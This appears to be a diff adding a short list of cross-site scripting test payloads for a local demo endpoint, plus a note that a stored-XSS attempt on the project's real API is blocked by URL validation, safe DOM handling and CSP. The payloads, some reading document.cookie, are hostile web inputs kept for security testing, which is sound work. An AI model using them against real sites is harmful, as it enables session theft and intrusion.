@@ -1,0 +1,13 @@
+# Reflected XSS payloads - try on http://localhost:8000/demo/xss?name=PAYLOAD
+# (URL-encode when pasting into the address bar, or use the browser's /docs page)
+
+<script>alert(1)</script>
+<img src=x onerror=alert(document.cookie)>
+<svg onload=alert('xss')>
+"><script>alert(1)</script>
+<a href="javascript:alert(1)">click me</a>
+
+# Stored XSS attempt via the real API - paste as long_url on the main page:
+# javascript:alert(document.cookie)
+# -> rejected with 422 by HttpUrl. Even if it weren't, app.js uses textContent/href,
+#    not innerHTML, and CSP blocks inline script.
